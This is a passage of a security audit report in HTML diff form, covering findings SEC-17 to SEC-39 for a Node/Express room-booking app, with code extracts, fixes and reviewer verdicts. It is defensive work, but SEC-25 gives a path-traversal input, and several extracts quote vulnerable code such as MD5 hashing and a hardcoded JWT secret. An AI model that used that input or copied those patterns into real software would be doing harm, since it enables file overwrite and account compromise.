+<p class="finding-tags"><span class="finding-id">SEC-17</span> <span class="badge major">Major</span> <code>package.json:21</code></p>
+<h3>nodemailer 6.4.2 has critical header and command injection advisories</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components; OWASP A03:2021 – Injection</dd>
+<dt>Finding</dt><dd><p>npm audit reports critical advisories for nodemailer &lt;=10.1.3: header injection, command injection, ReDoS and recipient-domain confusion. The e-mail addresses come from the registration form (auth.js line 15), so the injection surface is user-controlled.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;nodemailer&quot;: &quot;6.4.2&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Update to a patched release, for example &quot;nodemailer&quot;: &quot;10.6.3&quot; (major version change: review the createTransport options in mail.js), and validate the e-mail address format before sending.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from critical to major.</p><p>nodemailer 6.4.2 is pinned at line 21 and used in src/utils/mail.js, and the user-supplied email from the registration form reaches the sendMail &quot;to&quot; field (auth.js line 21). The vulnerable version is real, but the exact advisory severity cannot be checked in the repository, so the rating is lowered to major.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-18" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-18</span> <span class="badge major">Major</span> <code>package.json:23</code></p>
+<h3>request 2.88.0 is deprecated, has critical SSRF advisories and is not used</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A10:2021 – Server-Side Request Forgery; OWASP A06:2021 – Vulnerable and Outdated Components</dd>
+<dt>Finding</dt><dd><p>npm audit reports a critical SSRF advisory for request, which is deprecated, plus transitive form-data, qs and tough-cookie issues. No file in src/ requires it, so it adds attack surface for nothing.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;request&quot;: &quot;2.88.0&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Remove it: <code>npm uninstall request</code>, after confirming with <code>grep -r &quot;require(\&quot;request\&quot;)&quot; src</code> that nothing uses it.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from critical to major.</p><p>request 2.88.0 is declared at line 23 and no file in the repository requires it (only node-serialize, lodash and others are required), so it is never loaded at runtime. The package is installed by the Dockerfile&#39;s npm install with transitive advisories, but without any code path the exploitability is nil, so critical is lowered to major.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-19" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-19</span> <span class="badge major">Major</span> <code>package.json:25</code></p>
+<h3>sqlite3 4.0.6 has high-severity advisories (vulnerable node-pre-gyp and request)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components</dd>
+<dt>Finding</dt><dd><p>npm audit reports sqlite3 2.2.0 to 5.0.2 as vulnerable, through the node-pre-gyp chain (tar) and request. The 4.0.6 build also relies on native compilation against old Node ABIs, which the node:latest base image does not support out of the box.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;sqlite3&quot;: &quot;4.0.6&quot;</code></pre></dd>
+<dt>Fix</dt><dd><p>Upgrade to a current maintained sqlite3 release (the 5.x line or later, after checking the install on the chosen Node version), then re-run <code>npm audit</code> and confirm the advisories are gone.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>sqlite3 4.0.6 is pinned at line 25 and used in src/db.js, an old release with known transitive advisories via node-pre-gyp. The Dockerfile uses FROM node:latest, so the claim about native build incompatibility is unverified but does not change the major rating.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-20" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-20</span> <span class="badge major">Major</span> <code>src/routes/auth.js:8</code></p>
+<h3>Hardcoded fallback JWT signing secret</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A07:2021 – Identification and Authentication Failures; OWASP JWT Cheat Sheet (secret management)</dd>
+<dt>Finding</dt><dd><p>When JWT_SECRET is missing, tokens are signed with a public, guessable string. Any deployment that forgets the variable accepts tokens forged by anyone who has read the repository. The application does not refuse to start in this case.</p></dd>
+<dt>Extract</dt><dd><pre><code>const SECRET = process.env.JWT_SECRET || &quot;res************&quot;;</code></pre></dd>
+<dt>Fix</dt><dd><p>Remove the fallback and require the variable at startup:<br>const SECRET = process.env.JWT_SECRET;<br>if (!SECRET) throw new Error(&quot;JWT_SECRET must be set&quot;);</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 8 falls back to the literal &quot;res************&quot; when JWT_SECRET is unset, and nothing in the code refuses to start in that case. A local .env sets JWT_SECRET, which mitigates it for this deployment only, so the issue is conditional and stays major.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-21" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-21</span> <span class="badge major">Major</span> <code>src/routes/auth.js:11</code></p>
+<h3>Passwords hashed with unsalted MD5</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A02:2021 – Cryptographic Failures; OWASP Password Storage Cheat Sheet</dd>
+<dt>Finding</dt><dd><p>User passwords are stored as a fast, unsalted MD5 digest, used both at registration (line 18) and at login (line 29). Identical passwords give identical hashes, and rainbow tables or GPU brute force recover most of them in seconds once the users table is read (for example through the SQL injection flaws above).</p></dd>
+<dt>Extract</dt><dd><pre><code>return crypto.createHash(&quot;md5&quot;).update(motDePasse).digest(&quot;hex&quot;);</code></pre></dd>
+<dt>Fix</dt><dd><p>Use a salted, slow password hash such as bcrypt or argon2, and compare with the library&#39;s verify function:<br>const bcrypt = require(&quot;bcrypt&quot;);<br>const hash = await bcrypt.hash(motDePasse, 12);  // at registration<br>const ok = await bcrypt.compare(motDePasse, row.mot_de_passe);  // at login<br>Migrate existing hashes on the next successful login.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The hacher function on line 11 is a plain unsalted MD5 digest, used on registration (line 18) and login (line 29). No other hashing or salting is applied anywhere in the file.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-22" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-22</span> <span class="badge major">Major</span> <code>src/routes/auth.js:27</code></p>
+<h3>No limit on login attempts (no brute-force protection)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A07:2021 – Identification and Authentication Failures; OWASP Authentication Cheat Sheet (throttling)</dd>
+<dt>Finding</dt><dd><p>The login route accepts unlimited attempts per IP address or per account, with no lockout, delay or captcha. Combined with the weak MD5 hashing, a password can be guessed offline or online at full speed.</p></dd>
+<dt>Extract</dt><dd><pre><code>router.post(&quot;/login&quot;, function (req, res, next) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Add a rate limiter on the route, for example express-rate-limit with a limit of 5 to 10 attempts per 15 minutes per IP and per e-mail address, and return HTTP 429 when the limit is exceeded.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The /login route has no lockout, delay or throttling, and the repository has no rate-limiting dependency or middleware (search for rate/limit found none; server.js applies none to /api/auth). Attempts are unlimited.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-23" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-23</span> <span class="badge major">Major</span> <code>src/routes/auth.js:38</code></p>
+<h3>JWT issued without expiration</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A07:2021 – Identification and Authentication Failures; OWASP JWT Cheat Sheet (token lifetime)</dd>
+<dt>Finding</dt><dd><p>The token has no exp claim and never expires. A token stolen once, or a role that is later revoked (for example an admin demoted in the database), stays valid indefinitely, since no revocation mechanism exists.</p></dd>
+<dt>Extract</dt><dd><pre><code>const jeton = jwt.sign({ id: utilisateur.id, email: utilisateur.email, role: utilisateur.role }, SECRET);</code></pre></dd>
+<dt>Fix</dt><dd><p>Add a short lifetime and verify it on the server side:<br>const jeton = jwt.sign({ id: utilisateur.id, role: utilisateur.role }, SECRET, { expiresIn: &quot;1h&quot;, algorithm: &quot;HS256&quot; });</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>jwt.sign on line 38 passes no expiresIn option and the payload has no exp claim, so the token never expires. No revocation logic exists in the repository either.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-24" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-24</span> <span class="badge major">Major</span> <code>src/routes/auth.js:39</code></p>
+<h3>Login response returns the full user row, including the password hash</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control (excessive data exposure, OWASP API3:2023); OWASP A02:2021 – Cryptographic Failures</dd>
+<dt>Finding</dt><dd><p><code>utilisateur</code> is the raw SELECT * row, so the response contains mot_de_passe (the MD5 hash), telephone and role. Any leaked response or cached client exposes credential material that can be cracked offline.</p></dd>
+<dt>Extract</dt><dd><pre><code>res.json({ jeton, utilisateur });</code></pre></dd>
+<dt>Fix</dt><dd><p>Return only the fields the client needs:<br>res.json({ jeton, utilisateur: { id: utilisateur.id, email: utilisateur.email, association: utilisateur.association, role: utilisateur.role } });</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The login query is SELECT * and the row is returned unfiltered as <code>utilisateur</code> on line 39, so the response includes mot_de_passe (the MD5 hash, which register stores in that column), telephone and role.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-25" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-25</span> <span class="badge major">Major</span> <code>src/routes/export.js:23</code></p>
+<h3>Path traversal allows writing CSV files outside the export directory</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control (path traversal); CWE-22</dd>
+<dt>Finding</dt><dd><p>The same unchecked <code>nom</code> value decides where the CSV is written. <code>nom=../public/index</code> with a reservations CSV overwrites or creates files outside exports/. The write is limited to a file ending in .csv and to the reservations content, which reduces the impact compared with a full file write.</p></dd>
+<dt>Extract</dt><dd><pre><code>fs.writeFileSync(path.join(DOSSIER, nom + &quot;.csv&quot;), csv);</code></pre></dd>
+<dt>Fix</dt><dd><p>Validate the name with a whitelist regex (letters, digits, hyphen, underscore, length limit) before building the path, and reject anything else with HTTP 400, as shown in the command injection fix.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The unchecked nom value determines the write path of writeFileSync (line 23), so traversal can place a .csv file outside exports/. The impact is limited to CSV content and a .csv suffix, which justifies keeping major.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-26" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-26</span> <span class="badge major">Major</span> <code>src/routes/reservations.js:12</code></p>
+<h3>Reservation detail readable by any authenticated user (IDOR)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control (IDOR); OWASP API1:2023 – Broken Object Level Authorization</dd>
+<dt>Finding</dt><dd><p>GET /api/reservations/:id returns the full row (utilisateur_id, motif, tarif, statut) for any id. Iterating over integer ids lists every association&#39;s bookings. Since the JWT is not verified (see the authentification.js finding), no login is even needed.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.get(&quot;SELECT * FROM reservations WHERE id = ?&quot;, [req.params.id], function (err, resa) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Filter on the owner unless the caller is an admin:<br>db.get(&quot;SELECT * FROM reservations WHERE id = ? AND (utilisateur_id = ? OR ? = &#39;admin&#39;)&quot;, [req.params.id, req.utilisateur.id, req.utilisateur.role], cb);</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The GET /:id handler at line 12 selects the full row by req.params.id with no check against req.utilisateur, so any reservation is returned to any caller who passes the decode-only authentifier. The impact is limited to booking records, so major is retained rather than critical.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-27" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-27</span> <span class="badge major">Major</span> <code>src/routes/reservations.js:53</code></p>
+<h3>Any authenticated user can delete any reservation (no ownership check)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control (IDOR); OWASP API1:2023 – Broken Object Level Authorization</dd>
+<dt>Finding</dt><dd><p>DELETE removes a reservation by id, with no check that the caller owns it. Any user, or anyone with a forged token, can cancel the bookings of other associations, and the code returns 204 even when no row was deleted, so the attacker gets no feedback.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.run(&quot;DELETE FROM reservations WHERE id = ?&quot;, [req.params.id], function (err) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Restrict the delete to the owner or an admin:<br>db.run(&quot;DELETE FROM reservations WHERE id = ? AND (utilisateur_id = ? OR ? = &#39;admin&#39;)&quot;, [req.params.id, req.utilisateur.id, req.utilisateur.role], function (err) { ... });<br>and return 404 when this.changes === 0.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The DELETE handler at line 53 removes the row by id with no ownership check, and it returns 204 regardless of whether a row was deleted (line 55). The only gate is the decode-only authentifier, so any caller can cancel others&#39; reservations.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-28" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-28</span> <span class="badge major">Major</span> <code>src/routes/salles.js:14</code></p>
+<h3>Unauthenticated listing of every salle with all reservations and their owners</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A01:2021 – Broken Access Control; OWASP API3:2023 – Broken Object Property Level Authorization</dd>
+<dt>Finding</dt><dd><p>GET /api/salles has no authentication and embeds each salle&#39;s full reservation rows (utilisateur_id, motif, statut, tarif) in the response. Booking patterns and the internal identifiers of the associations are public. The query also uses string concatenation for salle.id; that value comes from the database, so the risk is limited, but it sets a bad pattern.</p></dd>
+<dt>Extract</dt><dd><pre><code>db.all(&quot;SELECT * FROM reservations WHERE salle_id = &quot; + salle.id, function (err2, resas) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Return only public fields (salle id, name, capacity, and for each reservation debut and fin with no owner or motif), and parameterise the query:<br>db.all(&quot;SELECT id, debut, fin FROM reservations WHERE salle_id = ?&quot;, [salle.id], cb);</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>GET /api/salles is mounted at server.js line 31 with no authentication, and line 14 runs SELECT * FROM reservations for each salle, which is embedded in the response (utilisateur_id, motif, statut, tarif). The README documents the listing as public, so the impact is partial (booking patterns and user identifiers exposed), which fits major; the concatenated salle.id is DB-sourced and low risk as the finding itself notes.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-29" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-29</span> <span class="badge major">Major</span> <code>src/server.js:41</code></p>
+<h3>Error handler returns stack traces and internal messages to the client</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A05:2021 – Security Misconfiguration; OWASP Error Handling Cheat Sheet</dd>
+<dt>Finding</dt><dd><p>Every unhandled error returns the full JavaScript stack trace (file paths, line numbers, module versions) and the raw error message, which in this code includes SQL error text. This helps an attacker map the server and tune the injection attacks above.</p></dd>
+<dt>Extract</dt><dd><pre><code>res.status(500).json({ erreur: err.message, pile: err.stack });</code></pre></dd>
+<dt>Fix</dt><dd><p>Log the error server-side and return a generic message:<br>app.use(function (err, req, res, next) {<br>  console.error(err);<br>  res.status(err.status || 500).json({ erreur: &quot;Erreur interne du serveur&quot; });<br>});</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The global error handler at line 41 returns err.message and err.stack in the JSON body for every error, and no other error middleware overrides it. Stack traces and raw SQL error text reach clients, which is an information leak that needs an error to be triggered.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-30" data-axis="security" data-severity="major">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-30</span> <span class="badge major">Major</span> <code>src/utils/mail.js:20</code></p>
+<h3>Plaintext password written to the application logs at registration</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A09:2021 – Security Logging and Monitoring Failures (sensitive data in logs); OWASP Logging Cheat Sheet</dd>
+<dt>Finding</dt><dd><p>The welcome helper receives { id, email, association, motDePasse } from auth.js line 21 and logs it as JSON. Every new account&#39;s clear-text password ends up in the stdout logs, the morgan/log collectors and any log backup.</p></dd>
+<dt>Extract</dt><dd><pre><code>console.log(&quot;Nouveau compte :&quot;, JSON.stringify(utilisateur));</code></pre></dd>
+<dt>Fix</dt><dd><p>Log only non-sensitive identifiers, and remove the password from the object passed to the mail helper:<br>console.log(&quot;Nouveau compte :&quot;, utilisateur.id);<br>and in auth.js line 21 pass { id: this.lastID, email, association } without motDePasse.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>auth.js line 21 passes motDePasse (the clear-text password from req.body) into mail.bienvenue, and line 20 of mail.js logs JSON.stringify of that object to the console. Clear-text passwords of new accounts are therefore written to logs; major severity fits a conditional, partial impact.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-31" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-31</span> <span class="badge minor">Minor</span> Repository as a whole</p>
+<h3>No lockfile: dependency versions are not pinned in the repository</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components; OWASP A08:2021 – Software and Data Integrity Failures</dd>
+<dt>Finding</dt><dd><p>No package-lock.json is committed, and the Dockerfile runs <code>npm install</code>, which resolves the transitive dependencies anew at each build. The build is not reproducible, and a compromised or malicious new release of a transitive package enters the image without review. The audit results also cover transitive packages that change over time.</p></dd>
+
+<dt>Fix</dt><dd><p>Run <code>npm install</code> once, commit package-lock.json, and build with <code>npm ci --omit=dev</code> in the Dockerfile instead of <code>npm install</code>.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The file list has no package-lock.json, yarn.lock or pnpm-lock.yaml, and Dockerfile line 5 runs <code>RUN npm install</code>, which re-resolves transitive dependencies at each build. Direct dependencies are exact-pinned in package.json, which limits the impact to transitive packages, so the minor severity is kept.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-32" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-32</span> <span class="badge minor">Minor</span> <code>Dockerfile:1</code></p>
+<h3>Unpinned base image (node:latest)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components; OWASP Docker Security Cheat Sheet (pin image versions)</dd>
+<dt>Finding</dt><dd><p><code>node:latest</code> changes with every upstream release, so builds are not reproducible and a new major Node version (or a compromised tag) can enter the image without review. The old packages in this project (sqlite3 4.0.6 in particular) need a specific Node ABI to compile.</p></dd>
+<dt>Extract</dt><dd><pre><code>FROM node:latest</code></pre></dd>
+<dt>Fix</dt><dd><p>Pin a supported LTS image, ideally with a digest:<br>FROM node:20-bookworm-slim</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 1 is <code>FROM node:latest</code>, an unpinned tag that moves with upstream releases, so builds are not reproducible. Impact is a supply-chain and reproducibility deviation rather than a direct exploit, so minor is appropriate.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-33" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-33</span> <span class="badge minor">Minor</span> <code>Dockerfile:8</code></p>
+<h3>Container runs as root with the nodemon development server</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A05:2021 – Security Misconfiguration; OWASP Docker Security Cheat Sheet (least privilege, USER)</dd>
+<dt>Finding</dt><dd><p>No USER instruction exists, so the Node process runs as root, and the CMD starts <code>npm run dev</code>, which runs nodemon (a file watcher, listed in dependencies) instead of <code>node src/server.js</code>. A code-execution flaw (see the node-serialize finding) then gives root inside the container, and the dev server increases the attack surface.</p></dd>
+<dt>Extract</dt><dd><pre><code>CMD [&quot;npm&quot;, &quot;run&quot;, &quot;dev&quot;]</code></pre></dd>
+<dt>Fix</dt><dd><p>Run as the unprivileged node user and start the production entry point:<br>USER node<br>CMD [&quot;node&quot;, &quot;src/server.js&quot;]</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The Dockerfile has no USER instruction, so the process runs as root, and line 8 runs <code>npm run dev</code>, which maps to <code>nodemon src/server.js</code> in package.json. nodemon is listed under &quot;dependencies&quot;, so the claim holds; the impact is a least-privilege deviation, hence minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-34" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-34</span> <span class="badge minor">Minor</span> <code>package.json:13</code></p>
+<h3>cookie-parser 1.4.3 has a low-severity advisory via the cookie package</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components</dd>
+<dt>Finding</dt><dd><p>npm audit reports cookie-parser 1.0.1 to 1.4.6 as vulnerable through the cookie dependency. The impact is low, but the cookie data is parsed on every request (server.js line 25).</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;cookie-parser&quot;: &quot;1.4.3&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Update the pin: &quot;cookie-parser&quot;: &quot;1.4.7&quot;</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>cookie-parser 1.4.3 is pinned at line 13 and applied globally in server.js line 25, so the cookie dependency is in the request path. The advisory is low severity, so minor is the correct rating.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-35" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-35</span> <span class="badge minor">Minor</span> <code>package.json:16</code></p>
+<h3>jsonwebtoken 8.5.0 has high-severity advisories (algorithm confusion, insecure default verify)</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A07:2021 – Identification and Authentication Failures; OWASP A06:2021 – Vulnerable and Outdated Components</dd>
+<dt>Finding</dt><dd><p>npm audit reports jsonwebtoken &lt;=8.5.1 with a signature validation bypass through the insecure default algorithm in jwt.verify(), and RSA-to-HMAC key confusion. The package is used in auth.js and in the middleware, so token validation depends on it directly.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;jsonwebtoken&quot;: &quot;8.5.0&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Update to &quot;jsonwebtoken&quot;: &quot;9.0.3&quot; (major version change: pass <code>algorithms: [&quot;HS256&quot;]</code> explicitly to jwt.verify, as in the middleware fix).</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span> Severity revised from major to minor.</p><p>jsonwebtoken 8.5.0 is pinned at line 16 and used in auth.js (sign) and in middleware/authentification.js. The middleware calls jwt.decode, not jwt.verify, so the verify-related advisory is not reached through this code; the outdated version stands but the exploitability claim is overstated and severity is lowered to minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-36" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-36</span> <span class="badge minor">Minor</span> <code>package.json:22</code></p>
+<h3>nodemon 2.0.2 (development tool) is in production dependencies with a moderate advisory</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A06:2021 – Vulnerable and Outdated Components; OWASP A05:2021 – Security Misconfiguration</dd>
+<dt>Finding</dt><dd><p>npm audit reports nodemon 1.3.5 to 2.0.16 (and 2.0.18) as vulnerable via update-notifier and its transitive packages (including the high-severity tar and path-to-regexp chain). The tool is a development watcher, but it is declared as a runtime dependency, so <code>npm install</code> in the image installs it on the production server.</p></dd>
+<dt>Extract</dt><dd><pre><code>&quot;nodemon&quot;: &quot;2.0.2&quot;,</code></pre></dd>
+<dt>Fix</dt><dd><p>Move it to devDependencies and update: <code>npm uninstall nodemon &amp;&amp; npm install --save-dev nodemon@2.0.22</code>.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>nodemon 2.0.2 is listed at line 22 under &quot;dependencies&quot; and is used only by the &quot;dev&quot; script (line 8), while the Dockerfile runs a plain npm install, so it lands in the production image with its transitive advisories. The impact of a dev watcher&#39;s advisories is low, so minor is kept.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-37" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-37</span> <span class="badge minor">Minor</span> <code>src/routes/auth.js:34</code></p>
+<h3>Login error messages reveal whether an e-mail account exists</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A07:2021 – Identification and Authentication Failures; OWASP Authentication Cheat Sheet (generic error messages)</dd>
+<dt>Finding</dt><dd><p>The two distinct messages let anyone enumerate the registered associations&#39; e-mail addresses without a password. The enumeration is combined with the absence of rate limiting.</p></dd>
+<dt>Extract</dt><dd><pre><code>res.status(401).json({ erreur: existe ? &quot;Mot de passe incorrect&quot; : &quot;Aucun compte pour cet e-mail&quot; });</code></pre></dd>
+<dt>Fix</dt><dd><p>Return one generic message for every failed login, for example &quot;E-mail ou mot de passe incorrect&quot;, with HTTP 401, and drop the second query on line 33.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>Line 34 returns &quot;Mot de passe incorrect&quot; when the account exists and &quot;Aucun compte pour cet e-mail&quot; otherwise, so the response distinguishes registered addresses. Impact is limited, which keeps it minor.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-38" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-38</span> <span class="badge minor">Minor</span> <code>src/routes/reservations.js:22</code></p>
+<h3>Reservation duration check bypassed by reversed or invalid dates</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A03:2021 – Injection (input validation); OWASP Input Validation Cheat Sheet</dd>
+<dt>Finding</dt><dd><p>The 72-hour limit is only checked as an upper bound. A <code>fin</code> earlier than <code>debut</code> gives a negative difference and is accepted, and invalid dates (moment is invalid) make toISOString() throw on line 27, which returns a 500 with a stack trace. salle_id and motif are also stored without any type or length validation.</p></dd>
+<dt>Extract</dt><dd><pre><code>if (fin.diff(debut, &quot;hours&quot;) &gt; 72) {</code></pre></dd>
+<dt>Fix</dt><dd><p>Validate the input before use:<br>if (!debut.isValid() || !fin.isValid() || fin.isSameOrBefore(debut)) return res.status(400).json({ erreur: &quot;Dates invalides&quot; });<br>and check that salle_id is a positive integer and motif is a bounded string.</p></dd>
+<dt>Review</dt><dd><p><span class="badge confirmed">Confirmed by review</span></p><p>The check at line 22 is only an upper bound, so a fin earlier than debut yields a negative diff and passes; this part is real. The claim that invalid dates make toISOString() throw on line 27 is inaccurate: moment 2.24.0 (package.json) returns null for invalid dates, and the debut/fin columns have no NOT NULL constraint (db.js lines 31-32), so no 500 is produced there.</p></dd>
+</dl>
+<p class="back"><a href="#findings">Back to the list</a></p>
+</article>
+<article class="finding card" id="SEC-39" data-axis="security" data-severity="minor">
+<header class="finding-header">
+<p class="finding-tags"><span class="finding-id">SEC-39</span> <span class="badge minor">Minor</span> <code>src/server.js:19</code></p>
+<h3>No security headers middleware (helmet) on the Express application</h3>
+</header>
+<dl>
+<dt>Rule</dt><dd>OWASP A05:2021 – Security Misconfiguration; OWASP HTTP Headers Cheat Sheet</dd>
+<dt>Finding</dt><dd><p>The application sends no security headers (X-Content-Type-Options, X-Frame-Options or frame-ancestors, Strict-Transport-Security, Content-Security-Policy, Referrer-Policy), and Express advertises itself through X-Powered-By. helmet is not in package.json.</p></dd>
+<dt>Extract</dt><dd><pre><code>const app = express();</code></pre></dd>
+<dt>Fix</dt><dd><p>Add helmet before the routes:<br>const helmet = require(&quot;helmet&quot;);<br>app.use(helmet());<br>app.disable(&quot;x-powered-by&quot;);<br>and declare helmet in package.json.</p></dd>
